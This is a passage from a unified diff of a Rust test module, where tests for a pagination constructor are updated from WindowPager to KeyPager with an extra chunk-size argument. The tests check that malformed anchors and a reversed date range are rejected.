         assert!(err.contains("cùng start_stamp"), "lỗi phải nói về giây quá dày: {err}");
     }
@@ -648,8 +826,8 @@ mod tests {
 
     #[test]
     fn rejects_bad_anchors_and_range() {
-        assert!(WindowPager::new("6118'", "154", "2026-12-11", "2026-12-11", 2000).is_err());
-        assert!(WindowPager::new("6118", "15a4", "2026-12-11", "2026-12-11", 2000).is_err());
-        assert!(WindowPager::new("6118", "154", "2026-12-12", "2026-12-11", 2000).is_err());
+        assert!(KeyPager::new("6118'", "154", "2026-12-11", "2026-12-11", 2000, MAX_CHUNK).is_err());
+        assert!(KeyPager::new("6118", "15a4", "2026-12-11", "2026-12-11", 2000, MAX_CHUNK).is_err());
+        assert!(KeyPager::new("6118", "154", "2026-12-12", "2026-12-11", 2000, MAX_CHUNK).is_err());
     }
 }
